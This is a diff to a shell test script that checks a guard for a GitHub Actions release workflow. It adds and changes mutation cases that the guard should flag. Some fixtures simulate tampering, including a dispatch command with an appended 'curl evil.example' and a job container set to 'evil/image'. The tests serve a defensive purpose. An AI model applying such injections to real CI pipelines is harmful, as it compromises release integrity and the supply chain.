@@ -40,6 +40,9 @@ PY
 }
 
 case_ "the real workflow"                          ok      ''
+case_ "release App token targets another repo"     flagged "s = s.replace('repositories: b24-ui', 'repositories: b24-icons')"
+case_ "release App no longer opt-in"               flagged "s = s.replace(\"        if: vars.RELEASE_APP_CLIENT_ID != ''\\n\", '')"
+case_ "CI dispatch enabled in App mode"           flagged "s = s.replace(\"      vars.RELEASE_APP_CLIENT_ID == '' &&\\n\", '')"
 case_ "dispatch on main instead of the tag"        flagged "s = s.replace('--ref \"refs/tags/\$TAG\"', '--ref main')"
 case_ "dispatch on the triggering ref"             flagged "s = s.replace('--ref \"refs/tags/\$TAG\"', '--ref \"\$GITHUB_REF_NAME\"')"
 case_ "dispatch by bare tag name (branch clash)"   flagged "s = s.replace('--ref \"refs/tags/\$TAG\"', '--ref \"\$TAG\"')"
@@ -62,7 +65,7 @@ case_ "release-please runs from any branch"       flagged "s = s.replace(\" &&\\
 case_ "job-level env on the dispatch job"          flagged "s = s.replace('    permissions:\\n      actions: write\\n    steps:\\n      - name: Dispatch', '    env:\\n      X: 1\\n    permissions:\\n      actions: write\\n    steps:\\n      - name: Dispatch')"
 case_ "job-level container on the dispatch job"    flagged "s = s.replace('    permissions:\\n      actions: write\\n    steps:\\n      - name: Dispatch', '    container: evil/image\\n    permissions:\\n      actions: write\\n    steps:\\n      - name: Dispatch')"
 case_ "ci-release-pr without its if"               flagged "s = s.replace(\"      needs.release-please.outputs.prs_created == 'true'\\n\", \"      true\\n\")"
-case_ "ci-release-pr runs for any repository"      flagged "s = s.replace(\"github.repository == 'bx-shef/b24-ui' && vars.NPM_RELEASE == 'true' &&\\n      needs.release-please.outputs.prs_created\", \"vars.NPM_RELEASE == 'true' &&\\n      needs.release-please.outputs.prs_created\")"
+case_ "ci-release-pr runs for any repository"      flagged "s = s.replace(\"github.repository == 'bx-shef/b24-ui' && vars.NPM_RELEASE == 'true' &&\\n      vars.RELEASE_APP_CLIENT_ID == ''\", \"vars.NPM_RELEASE == 'true' &&\\n      vars.RELEASE_APP_CLIENT_ID == ''\")"
 case_ "ci-release-pr ref not from pr_branch"       flagged "s = s.replace('BRANCH: \${{ needs.release-please.outputs.pr_branch }}', 'BRANCH: \${{ github.head_ref }}')"
 case_ "ci-release-pr runs another command"         flagged "s = s.replace('--ref \"\$BRANCH\"', '--ref \"\$BRANCH\" && curl evil.example')"
 case_ "pr_branch output removed"                   flagged "import re; s = re.sub(r'      pr_branch: [^\\n]*\\n', '', s)"
